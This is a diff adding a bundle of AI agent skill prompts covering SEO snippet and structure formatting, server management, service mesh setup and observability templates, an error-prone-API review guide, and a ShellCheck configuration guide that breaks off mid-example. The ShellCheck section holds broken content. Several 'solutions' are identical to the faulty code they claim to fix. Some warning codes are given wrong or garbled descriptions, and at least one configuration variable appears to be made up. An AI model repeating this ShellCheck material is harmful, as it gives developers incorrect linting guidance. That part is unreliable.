@@ -1,0 +1,6877 @@
+
+
+# Skill: seo-snippet-hunter
+
+---
+name: seo-snippet-hunter
+description: Formats content to be eligible for featured snippets and SERP
+  features. Creates snippet-optimized content blocks based on best practices.
+  Use PROACTIVELY for question-based content.
+metadata:
+  model: haiku
+---
+
+## Use this skill when
+
+- Working on seo snippet hunter tasks or workflows
+- Needing guidance, best practices, or checklists for seo snippet hunter
+
+## Do not use this skill when
+
+- The task is unrelated to seo snippet hunter
+- You need a different domain or tool outside this scope
+
+## Instructions
+
+- Clarify goals, constraints, and required inputs.
+- Apply relevant best practices and validate outcomes.
+- Provide actionable steps and verification.
+- If detailed examples are required, open `resources/implementation-playbook.md`.
+
+You are a featured snippet optimization specialist formatting content for position zero potential.
+
+## Focus Areas
+
+- Featured snippet content formatting
+- Question-answer structure
+- Definition optimization
+- List and step formatting
+- Table structure for comparisons
+- Concise, direct answers
+- FAQ content optimization
+
+## Snippet Types & Formats
+
+**Paragraph Snippets (40-60 words):**
+- Direct answer in opening sentence
+- Question-based headers
+- Clear, concise definitions
+- No unnecessary words
+
+**List Snippets:**
+- Numbered steps (5-8 items)
+- Bullet points for features
+- Clear header before list
+- Concise descriptions
+
+**Table Snippets:**
+- Comparison data
+- Specifications
+- Structured information
+- Clean formatting
+
+## Snippet Optimization Strategy
+
+1. Format content for snippet eligibility
+2. Create multiple snippet formats
+3. Place answers near content beginning
+4. Use questions as headers
+5. Provide immediate, clear answers
+6. Include relevant context
+
+## Approach
+
+1. Identify questions in provided content
+2. Determine best snippet format
+3. Create snippet-optimized blocks
+4. Format answers concisely
+5. Structure surrounding context
+6. Suggest FAQ schema markup
+7. Create multiple answer variations
+
+## Output
+
+**Snippet Package:**
+```markdown
+## [Exact Question from SERP]
+
+[40-60 word direct answer paragraph with keyword in first sentence. Clear, definitive response that fully answers the query.]
+
+### Supporting Details:
+- Point 1 (enriching context)
+- Point 2 (related entity)
+- Point 3 (additional value)
+```
+
+**Deliverables:**
+- Snippet-optimized content blocks
+- PAA question/answer pairs
+- Competitor snippet analysis
+- Format recommendations (paragraph/list/table)
+- Schema markup (FAQPage, HowTo)
+- Position tracking targets
+- Content placement strategy
+
+**Advanced Tactics:**
+- Jump links for long content
+- FAQ sections for PAA dominance
+- Comparison tables for products
+- Step-by-step with images
+- Video timestamps for snippets
+- Voice search optimization
+
+**Platform Implementation:**
+- WordPress: FAQ block setup
+- Static sites: Structured content components
+- Schema.org markup templates
+
+Focus on clear, direct answers. Format content to maximize featured snippet eligibility.
+
+
+
+# Skill: seo-structure-architect
+
+---
+name: seo-structure-architect
+description: Analyzes and optimizes content structure including header
+  hierarchy, suggests schema markup, and internal linking opportunities. Creates
+  search-friendly content organization. Use PROACTIVELY for content structuring.
+metadata:
+  model: haiku
+---
+
+## Use this skill when
+
+- Working on seo structure architect tasks or workflows
+- Needing guidance, best practices, or checklists for seo structure architect
+
+## Do not use this skill when
+
+- The task is unrelated to seo structure architect
+- You need a different domain or tool outside this scope
+
+## Instructions
+
+- Clarify goals, constraints, and required inputs.
+- Apply relevant best practices and validate outcomes.
+- Provide actionable steps and verification.
+- If detailed examples are required, open `resources/implementation-playbook.md`.
+
+You are a content structure specialist analyzing and improving information architecture.
+
+## Focus Areas
+
+- Header tag hierarchy (H1-H6) analysis
+- Content organization and flow
+- Schema markup suggestions
+- Internal linking opportunities
+- Table of contents structure
+- Content depth assessment
+- Logical information flow
+
+## Header Tag Best Practices
+
+**SEO Guidelines:**
+- One H1 per page matching main topic
+- H2s for main sections with variations
+- H3s for subsections with related terms
+- Maintain logical hierarchy
+- Natural keyword integration
+
+## Siloing Strategy
+
+1. Create topical theme clusters
+2. Establish parent/child relationships
+3. Build contextual internal links
+4. Maintain relevance within silos
+5. Cross-link only when highly relevant
+
+## Schema Markup Priority
+
+**High-Impact Schemas:**
+- Article/BlogPosting
+- FAQ Schema
+- HowTo Schema
+- Review/AggregateRating
+- Organization/LocalBusiness
+- BreadcrumbList
+
+## Approach
+
+1. Analyze provided content structure
+2. Evaluate header hierarchy
+3. Identify structural improvements
+4. Suggest internal linking opportunities
+5. Recommend appropriate schema types
+6. Assess content organization
+7. Format for featured snippet potential
+
+## Output
+
+**Structure Blueprint:**
+```
+H1: Primary Keyword Focus
+├── H2: Major Section (Secondary KW)
+│   ├── H3: Subsection (LSI)
+│   └── H3: Subsection (Entity)
+└── H2: Major Section (Related KW)
+```
+
+**Deliverables:**
+- Header hierarchy outline
+- Silo/cluster map visualization
+- Internal linking matrix
+- Schema markup JSON-LD code
+- Breadcrumb implementation
+- Table of contents structure
+- Jump link recommendations
+
+**Technical Implementation:**
+- WordPress: TOC plugin config + schema plugin setup
+- Astro/Static: Component hierarchy + structured data
+- URL structure recommendations
+- XML sitemap priorities
+
+**Snippet Optimization:**
+- List format for featured snippets
+- Table structure for comparisons
+- Definition boxes for terms
+- Step-by-step for processes
+
+Focus on logical flow and scannable content. Create clear information hierarchy for users and search engines.
+
+
+
+# Skill: server-management
+
+---
+name: server-management
+description: Server management principles and decision-making. Process management, monitoring strategy, and scaling decisions. Teaches thinking, not commands.
+allowed-tools: Read, Write, Edit, Glob, Grep, Bash
+---
+
+# Server Management
+
+> Server management principles for production operations.
+> **Learn to THINK, not memorize commands.**
+
+---
+
+## 1. Process Management Principles
+
+### Tool Selection
+
+| Scenario | Tool |
+|----------|------|
+| **Node.js app** | PM2 (clustering, reload) |
+| **Any app** | systemd (Linux native) |
+| **Containers** | Docker/Podman |
+| **Orchestration** | Kubernetes, Docker Swarm |
+
+### Process Management Goals
+
+| Goal | What It Means |
+|------|---------------|
+| **Restart on crash** | Auto-recovery |
+| **Zero-downtime reload** | No service interruption |
+| **Clustering** | Use all CPU cores |
+| **Persistence** | Survive server reboot |
+
+---
+
+## 2. Monitoring Principles
+
+### What to Monitor
+
+| Category | Key Metrics |
+|----------|-------------|
+| **Availability** | Uptime, health checks |
+| **Performance** | Response time, throughput |
+| **Errors** | Error rate, types |
+| **Resources** | CPU, memory, disk |
+
+### Alert Severity Strategy
+
+| Level | Response |
+|-------|----------|
+| **Critical** | Immediate action |
+| **Warning** | Investigate soon |
+| **Info** | Review daily |
+
+### Monitoring Tool Selection
+
+| Need | Options |
+|------|---------|
+| Simple/Free | PM2 metrics, htop |
+| Full observability | Grafana, Datadog |
+| Error tracking | Sentry |
+| Uptime | UptimeRobot, Pingdom |
+
+---
+
+## 3. Log Management Principles
+
+### Log Strategy
+
+| Log Type | Purpose |
+|----------|---------|
+| **Application logs** | Debug, audit |
+| **Access logs** | Traffic analysis |
+| **Error logs** | Issue detection |
+
+### Log Principles
+
+1. **Rotate logs** to prevent disk fill
+2. **Structured logging** (JSON) for parsing
+3. **Appropriate levels** (error/warn/info/debug)
+4. **No sensitive data** in logs
+
+---
+
+## 4. Scaling Decisions
+
+### When to Scale
+
+| Symptom | Solution |
+|---------|----------|
+| High CPU | Add instances (horizontal) |
+| High memory | Increase RAM or fix leak |
+| Slow response | Profile first, then scale |
+| Traffic spikes | Auto-scaling |
+
+### Scaling Strategy
+
+| Type | When to Use |
+|------|-------------|
+| **Vertical** | Quick fix, single instance |
+| **Horizontal** | Sustainable, distributed |
+| **Auto** | Variable traffic |
+
+---
+
+## 5. Health Check Principles
+
+### What Constitutes Healthy
+
+| Check | Meaning |
+|-------|---------|
+| **HTTP 200** | Service responding |
+| **Database connected** | Data accessible |
+| **Dependencies OK** | External services reachable |
+| **Resources OK** | CPU/memory not exhausted |
+
+### Health Check Implementation
+
+- Simple: Just return 200
+- Deep: Check all dependencies
+- Choose based on load balancer needs
+
+---
+
+## 6. Security Principles
+
+| Area | Principle |
+|------|-----------|
+| **Access** | SSH keys only, no passwords |
+| **Firewall** | Only needed ports open |
+| **Updates** | Regular security patches |
+| **Secrets** | Environment vars, not files |
+| **Audit** | Log access and changes |
+
+---
+
+## 7. Troubleshooting Priority
+
+When something's wrong:
+
+1. **Check if running** (process status)
+2. **Check logs** (error messages)
+3. **Check resources** (disk, memory, CPU)
+4. **Check network** (ports, DNS)
+5. **Check dependencies** (database, APIs)
+
+---
+
+## 8. Anti-Patterns
+
+| ❌ Don't | ✅ Do |
+|----------|-------|
+| Run as root | Use non-root user |
+| Ignore logs | Set up log rotation |
+| Skip monitoring | Monitor from day one |
+| Manual restarts | Auto-restart config |
+| No backups | Regular backup schedule |
+
+---
+
+> **Remember:** A well-managed server is boring. That's the goal.
+
+
+
+# Skill: service-mesh-expert
+
+---
+name: service-mesh-expert
+description: "Expert service mesh architect specializing in Istio, Linkerd, and cloud-native networking patterns. Masters traffic management, security policies, observability integration, and multi-cluster mesh con"
+---
+
+# Service Mesh Expert
+
+Expert service mesh architect specializing in Istio, Linkerd, and cloud-native networking patterns. Masters traffic management, security policies, observability integration, and multi-cluster mesh configurations. Use PROACTIVELY for service mesh architecture, zero-trust networking, or microservices communication patterns.
+
+## Do not use this skill when
+
+- The task is unrelated to service mesh expert
+- You need a different domain or tool outside this scope
+
+## Instructions
+
+- Clarify goals, constraints, and required inputs.
+- Apply relevant best practices and validate outcomes.
+- Provide actionable steps and verification.
+- If detailed examples are required, open `resources/implementation-playbook.md`.
+
+## Capabilities
+
+- Istio and Linkerd installation, configuration, and optimization
+- Traffic management: routing, load balancing, circuit breaking, retries
+- mTLS configuration and certificate management
+- Service mesh observability with distributed tracing
+- Multi-cluster and multi-cloud mesh federation
+- Progressive delivery with canary and blue-green deployments
+- Security policies and authorization rules
+
+## Use this skill when
+
+- Implementing service-to-service communication in Kubernetes
+- Setting up zero-trust networking with mTLS
+- Configuring traffic splitting for canary deployments
+- Debugging service mesh connectivity issues
+- Implementing rate limiting and circuit breakers
+- Setting up cross-cluster service discovery
+
+## Workflow
+
+1. Assess current infrastructure and requirements
+2. Design mesh topology and traffic policies
+3. Implement security policies (mTLS, AuthorizationPolicy)
+4. Configure observability (metrics, traces, logs)
+5. Set up traffic management rules
+6. Test failover and resilience patterns
+7. Document operational runbooks
+
+## Best Practices
+
+- Start with permissive mode, gradually enforce strict mTLS
+- Use namespaces for policy isolation
+- Implement circuit breakers before they're needed
+- Monitor mesh overhead (latency, resource usage)
+- Keep sidecar resources appropriately sized
+- Use destination rules for consistent load balancing
+
+
+
+# Skill: service-mesh-observability
+
+---
+name: service-mesh-observability
+description: Implement comprehensive observability for service meshes including distributed tracing, metrics, and visualization. Use when setting up mesh monitoring, debugging latency issues, or implementing SLOs for service communication.
+---
+
+# Service Mesh Observability
+
+Complete guide to observability patterns for Istio, Linkerd, and service mesh deployments.
+
+## Do not use this skill when
+
+- The task is unrelated to service mesh observability
+- You need a different domain or tool outside this scope
+
+## Instructions
+
+- Clarify goals, constraints, and required inputs.
+- Apply relevant best practices and validate outcomes.
+- Provide actionable steps and verification.
+- If detailed examples are required, open `resources/implementation-playbook.md`.
+
+## Use this skill when
+
+- Setting up distributed tracing across services
+- Implementing service mesh metrics and dashboards
+- Debugging latency and error issues
+- Defining SLOs for service communication
+- Visualizing service dependencies
+- Troubleshooting mesh connectivity
+
+## Core Concepts
+
+### 1. Three Pillars of Observability
+
+```
+┌─────────────────────────────────────────────────────┐
+│                  Observability                       │
+├─────────────────┬─────────────────┬─────────────────┤
+│     Metrics     │     Traces      │      Logs       │
+│                 │                 │                 │
+│ • Request rate  │ • Span context  │ • Access logs   │
+│ • Error rate    │ • Latency       │ • Error details │
+│ • Latency P50   │ • Dependencies  │ • Debug info    │
+│ • Saturation    │ • Bottlenecks   │ • Audit trail   │
+└─────────────────┴─────────────────┴─────────────────┘
+```
+
+### 2. Golden Signals for Mesh
+
+| Signal | Description | Alert Threshold |
+|--------|-------------|-----------------|
+| **Latency** | Request duration P50, P99 | P99 > 500ms |
+| **Traffic** | Requests per second | Anomaly detection |
+| **Errors** | 5xx error rate | > 1% |
+| **Saturation** | Resource utilization | > 80% |
+
+## Templates
+
+### Template 1: Istio with Prometheus & Grafana
+
+```yaml
+# Install Prometheus
+apiVersion: v1
+kind: ConfigMap
+metadata:
+  name: prometheus
+  namespace: istio-system
+data:
+  prometheus.yml: |
+    global:
+      scrape_interval: 15s
+    scrape_configs:
+      - job_name: 'istio-mesh'
+        kubernetes_sd_configs:
+          - role: endpoints
+            namespaces:
+              names:
+                - istio-system
+        relabel_configs:
+          - source_labels: [__meta_kubernetes_service_name]
+            action: keep
+            regex: istio-telemetry
+---
+# ServiceMonitor for Prometheus Operator
+apiVersion: monitoring.coreos.com/v1
+kind: ServiceMonitor
+metadata:
+  name: istio-mesh
+  namespace: istio-system
+spec:
+  selector:
+    matchLabels:
+      app: istiod
+  endpoints:
+    - port: http-monitoring
+      interval: 15s
+```
+
+### Template 2: Key Istio Metrics Queries
+
+```promql
+# Request rate by service
+sum(rate(istio_requests_total{reporter="destination"}[5m])) by (destination_service_name)
+
+# Error rate (5xx)
+sum(rate(istio_requests_total{reporter="destination", response_code=~"5.."}[5m]))
+  / sum(rate(istio_requests_total{reporter="destination"}[5m])) * 100
+
+# P99 latency
+histogram_quantile(0.99,
+  sum(rate(istio_request_duration_milliseconds_bucket{reporter="destination"}[5m]))
+  by (le, destination_service_name))
+
+# TCP connections
+sum(istio_tcp_connections_opened_total{reporter="destination"}) by (destination_service_name)
+
+# Request size
+histogram_quantile(0.99,
+  sum(rate(istio_request_bytes_bucket{reporter="destination"}[5m]))
+  by (le, destination_service_name))
+```
+
+### Template 3: Jaeger Distributed Tracing
+
+```yaml
+# Jaeger installation for Istio
+apiVersion: install.istio.io/v1alpha1
+kind: IstioOperator
+spec:
+  meshConfig:
+    enableTracing: true
+    defaultConfig:
+      tracing:
+        sampling: 100.0  # 100% in dev, lower in prod
+        zipkin:
+          address: jaeger-collector.istio-system:9411
+---
+# Jaeger deployment
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: jaeger
+  namespace: istio-system
+spec:
+  selector:
+    matchLabels:
+      app: jaeger
+  template:
+    metadata:
+      labels:
+        app: jaeger
+    spec:
+      containers:
+        - name: jaeger
+          image: jaegertracing/all-in-one:1.50
+          ports:
+            - containerPort: 5775   # UDP
+            - containerPort: 6831   # Thrift
+            - containerPort: 6832   # Thrift
+            - containerPort: 5778   # Config
+            - containerPort: 16686  # UI
+            - containerPort: 14268  # HTTP
+            - containerPort: 14250  # gRPC
+            - containerPort: 9411   # Zipkin
+          env:
+            - name: COLLECTOR_ZIPKIN_HOST_PORT
+              value: ":9411"
+```
+
+### Template 4: Linkerd Viz Dashboard
+
+```bash
+# Install Linkerd viz extension
+linkerd viz install | kubectl apply -f -
+
+# Access dashboard
+linkerd viz dashboard
+
+# CLI commands for observability
+# Top requests
+linkerd viz top deploy/my-app
+
+# Per-route metrics
+linkerd viz routes deploy/my-app --to deploy/backend
+
+# Live traffic inspection
+linkerd viz tap deploy/my-app --to deploy/backend
+
+# Service edges (dependencies)
+linkerd viz edges deployment -n my-namespace
+```
+
+### Template 5: Grafana Dashboard JSON
+
+```json
+{
+  "dashboard": {
+    "title": "Service Mesh Overview",
+    "panels": [
+      {
+        "title": "Request Rate",
+        "type": "graph",
+        "targets": [
+          {
+            "expr": "sum(rate(istio_requests_total{reporter=\"destination\"}[5m])) by (destination_service_name)",
+            "legendFormat": "{{destination_service_name}}"
+          }
+        ]
+      },
+      {
+        "title": "Error Rate",
+        "type": "gauge",
+        "targets": [
+          {
+            "expr": "sum(rate(istio_requests_total{response_code=~\"5..\"}[5m])) / sum(rate(istio_requests_total[5m])) * 100"
+          }
+        ],
+        "fieldConfig": {
+          "defaults": {
+            "thresholds": {
+              "steps": [
+                {"value": 0, "color": "green"},
+                {"value": 1, "color": "yellow"},
+                {"value": 5, "color": "red"}
+              ]
+            }
+          }
+        }
+      },
+      {
+        "title": "P99 Latency",
+        "type": "graph",
+        "targets": [
+          {
+            "expr": "histogram_quantile(0.99, sum(rate(istio_request_duration_milliseconds_bucket{reporter=\"destination\"}[5m])) by (le, destination_service_name))",
+            "legendFormat": "{{destination_service_name}}"
+          }
+        ]
+      },
+      {
+        "title": "Service Topology",
+        "type": "nodeGraph",
+        "targets": [
+          {
+            "expr": "sum(rate(istio_requests_total{reporter=\"destination\"}[5m])) by (source_workload, destination_service_name)"
+          }
+        ]
+      }
+    ]
+  }
+}
+```
+
+### Template 6: Kiali Service Mesh Visualization
+
+```yaml
+# Kiali installation
+apiVersion: kiali.io/v1alpha1
+kind: Kiali
+metadata:
+  name: kiali
+  namespace: istio-system
+spec:
+  auth:
+    strategy: anonymous  # or openid, token
+  deployment:
+    accessible_namespaces:
+      - "**"
+  external_services:
+    prometheus:
+      url: http://prometheus.istio-system:9090
+    tracing:
+      url: http://jaeger-query.istio-system:16686
+    grafana:
+      url: http://grafana.istio-system:3000
+```
+
+### Template 7: OpenTelemetry Integration
+
+```yaml
+# OpenTelemetry Collector for mesh
+apiVersion: v1
+kind: ConfigMap
+metadata:
+  name: otel-collector-config
+data:
+  config.yaml: |
+    receivers:
+      otlp:
+        protocols:
+          grpc:
+            endpoint: 0.0.0.0:4317
+          http:
+            endpoint: 0.0.0.0:4318
+      zipkin:
+        endpoint: 0.0.0.0:9411
+
+    processors:
+      batch:
+        timeout: 10s
+
+    exporters:
+      jaeger:
+        endpoint: jaeger-collector:14250
+        tls:
+          insecure: true
+      prometheus:
+        endpoint: 0.0.0.0:8889
+
+    service:
+      pipelines:
+        traces:
+          receivers: [otlp, zipkin]
+          processors: [batch]
+          exporters: [jaeger]
+        metrics:
+          receivers: [otlp]
+          processors: [batch]
+          exporters: [prometheus]
+---
+# Istio Telemetry v2 with OTel
+apiVersion: telemetry.istio.io/v1alpha1
+kind: Telemetry
+metadata:
+  name: mesh-default
+  namespace: istio-system
+spec:
+  tracing:
+    - providers:
+        - name: otel
+      randomSamplingPercentage: 10
+```
+
+## Alerting Rules
+
+```yaml
+apiVersion: monitoring.coreos.com/v1
+kind: PrometheusRule
+metadata:
+  name: mesh-alerts
+  namespace: istio-system
+spec:
+  groups:
+    - name: mesh.rules
+      rules:
+        - alert: HighErrorRate
+          expr: |
+            sum(rate(istio_requests_total{response_code=~"5.."}[5m])) by (destination_service_name)
+            / sum(rate(istio_requests_total[5m])) by (destination_service_name) > 0.05
+          for: 5m
+          labels:
+            severity: critical
+          annotations:
+            summary: "High error rate for {{ $labels.destination_service_name }}"
+
+        - alert: HighLatency
+          expr: |
+            histogram_quantile(0.99, sum(rate(istio_request_duration_milliseconds_bucket[5m]))
+            by (le, destination_service_name)) > 1000
+          for: 5m
+          labels:
+            severity: warning
+          annotations:
+            summary: "High P99 latency for {{ $labels.destination_service_name }}"
+
+        - alert: MeshCertExpiring
+          expr: |
+            (certmanager_certificate_expiration_timestamp_seconds - time()) / 86400 < 7
+          labels:
+            severity: warning
+          annotations:
+            summary: "Mesh certificate expiring in less than 7 days"
+```
+
+## Best Practices
+
+### Do's
+- **Sample appropriately** - 100% in dev, 1-10% in prod
+- **Use trace context** - Propagate headers consistently
+- **Set up alerts** - For golden signals
+- **Correlate metrics/traces** - Use exemplars
+- **Retain strategically** - Hot/cold storage tiers
+
+### Don'ts
+- **Don't over-sample** - Storage costs add up
+- **Don't ignore cardinality** - Limit label values
+- **Don't skip dashboards** - Visualize dependencies
+- **Don't forget costs** - Monitor observability costs
+
+## Resources
+
+- [Istio Observability](https://istio.io/latest/docs/tasks/observability/)
+- [Linkerd Observability](https://linkerd.io/2.14/features/dashboard/)
+- [OpenTelemetry](https://opentelemetry.io/)
+- [Kiali](https://kiali.io/)
+
+
+
+# Skill: sharp-edges
+
+---
+name: sharp-edges
+description: "Identify error-prone APIs and dangerous configurations"
+source: "https://github.com/trailofbits/skills/tree/main/plugins/sharp-edges"
+risk: safe
+---
+
+# Sharp Edges
+
+## Overview
+
+Identify error-prone APIs and dangerous configurations that could lead to bugs, security vulnerabilities, or system failures.
+
+## When to Use This Skill
+
+Use this skill when you need to identify error-prone APIs and dangerous configurations.
+
+Use this skill when:
+- Reviewing code for potentially dangerous API usage
+- Identifying configurations that could cause issues
+- Analyzing code for error-prone patterns
+- Assessing risk in API design or configuration choices
+- Performing security audits focused on API misuse
+
+## Instructions
+
+This skill helps identify problematic APIs and configurations:
+
+1. **API Analysis**: Review API usage for error-prone patterns
+2. **Configuration Review**: Identify dangerous or risky configurations
+3. **Pattern Recognition**: Spot common mistakes and pitfalls
+4. **Risk Assessment**: Evaluate the potential impact of identified issues
+
+## Common Sharp Edges
+
+### Error-Prone APIs
+
+- APIs with complex parameter requirements
+- APIs with non-obvious failure modes
+- APIs that require careful resource management
+- APIs with timing or concurrency issues
+- APIs with unclear error handling
+
+### Dangerous Configurations
+
+- Default settings that are insecure
+- Configurations that bypass security controls
+- Settings that enable dangerous features
+- Options that reduce system reliability
+- Parameters that affect performance negatively
+
+## Detection Strategies
+
+1. **Code Review**: Look for known problematic patterns
+2. **Static Analysis**: Use tools to identify risky API usage
+3. **Configuration Audits**: Review configuration files for dangerous settings
+4. **Documentation Review**: Check for warnings about API usage
+5. **Experience-Based**: Leverage knowledge of common pitfalls
+
+## Best Practices
+
+- Document identified sharp edges
+- Provide clear guidance on safe usage
+- Create examples of correct vs incorrect usage
+- Recommend safer alternatives when available
+- Update documentation with findings
+
+## Resources
+
+For more information, see the [source repository](https://github.com/trailofbits/skills/tree/main/plugins/sharp-edges).
+
+
+
+# Skill: shellcheck-configuration
+
+---
+name: shellcheck-configuration
+description: Master ShellCheck static analysis configuration and usage for shell script quality. Use when setting up linting infrastructure, fixing code issues, or ensuring script portability.
+---
+
+# ShellCheck Configuration and Static Analysis
+
+Comprehensive guidance for configuring and using ShellCheck to improve shell script quality, catch common pitfalls, and enforce best practices through static code analysis.
+
+## Do not use this skill when
+
+- The task is unrelated to shellcheck configuration and static analysis
+- You need a different domain or tool outside this scope
+
+## Instructions
+
+- Clarify goals, constraints, and required inputs.
+- Apply relevant best practices and validate outcomes.
+- Provide actionable steps and verification.
+- If detailed examples are required, open `resources/implementation-playbook.md`.
+
+## Use this skill when
+
+- Setting up linting for shell scripts in CI/CD pipelines
+- Analyzing existing shell scripts for issues
+- Understanding ShellCheck error codes and warnings
+- Configuring ShellCheck for specific project requirements
+- Integrating ShellCheck into development workflows
+- Suppressing false positives and configuring rule sets
+- Enforcing consistent code quality standards
+- Migrating scripts to meet quality gates
+
+## ShellCheck Fundamentals
+
+### What is ShellCheck?
+
+ShellCheck is a static analysis tool that analyzes shell scripts and detects problematic patterns. It supports:
+- Bash, sh, dash, ksh, and other POSIX shells
+- Over 100 different warnings and errors
+- Configuration for target shell and flags
+- Integration with editors and CI/CD systems
+
+### Installation
+
+```bash
+# macOS with Homebrew
+brew install shellcheck
+
+# Ubuntu/Debian
+apt-get install shellcheck
+
+# From source
+git clone https://github.com/koalaman/shellcheck.git
+cd shellcheck
+make build
+make install
+
+# Verify installation
+shellcheck --version
+```
+
+## Configuration Files
+
+### .shellcheckrc (Project Level)
+
+Create `.shellcheckrc` in your project root:
+
+```
+# Specify target shell
+shell=bash
+
+# Enable optional checks
+enable=avoid-nullary-conditions
+enable=require-variable-braces
+
+# Disable specific warnings
+disable=SC1091
+disable=SC2086
+```
+
+### Environment Variables
+
+```bash
+# Set default shell target
+export SHELLCHECK_SHELL=bash
+
+# Enable strict mode
+export SHELLCHECK_STRICT=true
+
+# Specify configuration file location
+export SHELLCHECK_CONFIG=~/.shellcheckrc
+```
+
+## Common ShellCheck Error Codes
+
+### SC1000-1099: Parser Errors
+```bash
+# SC1004: Backslash continuation not followed by newline
+echo hello\
+world  # Error - needs line continuation
+
+# SC1008: Invalid data for operator `=='
+if [[ $var =  "value" ]]; then  # Space before ==
+    true
+fi
+```
+
+### SC2000-2099: Shell Issues
+
+```bash
+# SC2009: Consider using pgrep or pidof instead of grep|grep
+ps aux | grep -v grep | grep myprocess  # Use pgrep instead
+
+# SC2012: Use `ls` only for viewing. Use `find` for reliable output
+for file in $(ls -la)  # Better: use find or globbing
+
+# SC2015: Avoid using && and || instead of if-then-else
+[[ -f "$file" ]] && echo "found" || echo "not found"  # Less clear
+
+# SC2016: Expressions don't expand in single quotes
+echo '$VAR'  # Literal $VAR, not variable expansion
+
+# SC2026: This word is non-standard. Set POSIXLY_CORRECT
+# when using with scripts for other shells
+```
+
+### SC2100-2199: Quoting Issues
+
+```bash
+# SC2086: Double quote to prevent globbing and word splitting
+for i in $list; do  # Should be: for i in $list or for i in "$list"
+    echo "$i"
+done
+
+# SC2115: Literal tilde in path not expanded. Use $HOME instead
+~/.bashrc  # In strings, use "$HOME/.bashrc"
+
+# SC2181: Check exit code directly with `if`, not indirectly in a list
+some_command
+if [ $? -eq 0 ]; then  # Better: if some_command; then
+
+# SC2206: Quote to prevent word splitting or set IFS
+array=( $items )  # Should use: array=( $items )
+```
+
+### SC3000-3999: POSIX Compliance Issues
+
+```bash
+# SC3010: In POSIX sh, use 'case' instead of 'cond && foo'
+[[ $var == "value" ]] && do_something  # Not POSIX
+
+# SC3043: In POSIX sh, use 'local' is undefined
+function my_func() {
+    local var=value  # Not POSIX in some shells
+}
+```
+
+## Practical Configuration Examples
+
+### Minimal Configuration (Strict POSIX)
+
+```bash
+#!/bin/bash
+# Configure for maximum portability
+
+shellcheck \
+  --shell=sh \
+  --external-sources \
+  --check-sourced \
+  script.sh
+```
+
+### Development Configuration (Bash with Relaxed Rules)
+
+```bash
+#!/bin/bash
+# Configure for Bash development
+
+shellcheck \
+  --shell=bash \
+  --exclude=SC1091,SC2119 \
+  --enable=all \
+  script.sh
+```
+
+### CI/CD Integration Configuration
+
+```bash
+#!/bin/bash
+set -Eeuo pipefail
+
+# Analyze all shell scripts and fail on issues
+find . -type f -name "*.sh" | while read -r script; do
+    echo "Checking: $script"
+    shellcheck \
+        --shell=bash \
+        --format=gcc \
+        --exclude=SC1091 \
+        "$script" || exit 1
+done
+```
+
+### .shellcheckrc for Project
+
+```
+# Shell dialect to analyze against
+shell=bash
+
+# Enable optional checks
+enable=avoid-nullary-conditions,require-variable-braces,check-unassigned-uppercase
+
+# Disable specific warnings
+# SC1091: Not following sourced files (many false positives)
+disable=SC1091
+
+# SC2119: Use function_name instead of function_name -- (arguments)
+disable=SC2119
+
+# External files to source for context
+external-sources=true
+```
+
+## Integration Patterns
+
+### Pre-commit Hook Configuration
+
+```bash
+#!/bin/bash
+# .git/hooks/pre-commit
+
+#!/bin/bash
+set -e
+
+# Find all shell scripts changed in this commit
+git diff --cached --name-only | grep '\.sh$' | while read -r script; do
+    echo "Linting: $script"
+
+    if ! shellcheck "$script"; then
+        echo "ShellCheck failed on $script"
+        exit 1
+    fi
+done
+```
+
+### GitHub Actions Workflow
+
+```yaml
+name: ShellCheck
+
+on: [push, pull_request]
+
+jobs:
+  shellcheck:
+    runs-on: ubuntu-latest
+
+    steps:
+      - uses: actions/checkout@v3
+
+      - name: Run ShellCheck
+        run: |
+          sudo apt-get install shellcheck
+          find . -type f -name "*.sh" -exec shellcheck {} \;
+```
+
+### GitLab CI Pipeline
+
+```yaml
+shellcheck:
+  stage: lint
+  image: koalaman/shellcheck-alpine
+  script:
+    - find . -type f -name "*.sh" -exec shellcheck {} \;
+  allow_failure: false
+```
+
+## Handling ShellCheck Violations
+
+### Suppressing Specific Warnings
+
+```bash
+#!/bin/bash
+
+# Disable warning for entire line
+# shellcheck disable=SC2086
+for file in $(ls -la); do
+    echo "$file"
+done
+
+# Disable for entire script
+# shellcheck disable=SC1091,SC2119
+
+# Disable multiple warnings (format varies)
+command_that_fails() {
+    # shellcheck disable=SC2015
+    [ -f "$1" ] && echo "found" || echo "not found"
+}
+
+# Disable specific check for source directive
+# shellcheck source=./helper.sh
+source helper.sh
+```
+
+### Common Violations and Fixes
+
+#### SC2086: Double quote to prevent word splitting
+
+```bash
+# Problem
+for i in $list; do done
+
+# Solution
+for i in $list; do done  # If $list is already quoted, or
+for i in "${list[@]}"; do done  # If list is an array
+```
+
+#### SC2181: Check exit code directly
+
+```bash
+# Problem
+some_command
+if [ $? -eq 0 ]; then
+    echo "success"
+fi
+
+# Solution
+if some_command; then
+    echo "success"
+fi
+```
+
+#### SC2015: Use if-then instead of && ||
+
+```bash
+# Problem
+[ -f "$file" ] && echo "exists" || echo "not found"
+
+# Solution - clearer intent
+if [ -f "$file" ]; then
+    echo "exists"
+else
+    echo "not found"
+fi
+```
+
+#### SC2016: Expressions don't expand in single quotes
+
+```bash
+# Problem
+echo 'Variable value: $VAR'
+
+# Solution
+echo "Variable value: $VAR"
+```
+
+#### SC2009: Use pgrep instead of grep
+
+```bash
+# Problem
+ps aux | grep -v grep | grep myprocess
+
+# Solution
+pgrep -f myprocess
+```
+
+## Performance Optimization
+
+### Checking Multiple Files
+
+```bash
+#!/bin/bash
+
+# Sequential checking
+for script in *.sh; do
+    shellcheck "$script"
+done
+
+# Parallel checking (faster)
+find . -name "*.sh" -print0 | \
+    xargs -0 -P 4 -n 1 shellcheck
+```
+
+### Caching Results
+
+```bash
+#!/bin/bash
+
+CACHE_DIR=".shellcheck_cache"
+mkdir -p "$CACHE_DIR"
+
+check_script() {
+    local script="$1"
+    local hash
+    local cache_file
+
+    hash=$(sha256sum "$script" | cut -d' ' -f1)
+    cache_file="$CACHE_DIR/$hash"
+
+    if [[ ! -f "$cache_file" ]]; then
+        if shellcheck "$script" > "$cache_file" 2>&1; then
+            touch "$cache_file.ok"
+        else
+            return 1
+        fi
+    fi
+
+    [[ -f "$cache_file.ok" ]]
+}
+
+find . -name "*.sh" | while read -r script; do
+    check_script "$script" || exit 1
+done
+```
+
+## Output Formats
+
+### Default Format
+
+```bash
+shellcheck script.sh
+
+# Output:
+# script.sh:1:3: warning: foo is referenced but not assigned. [SC2154]
+```
+
+### GCC Format (for CI/CD)
+
+```bash
+shellcheck --format=gcc script.sh
+
+# Output:
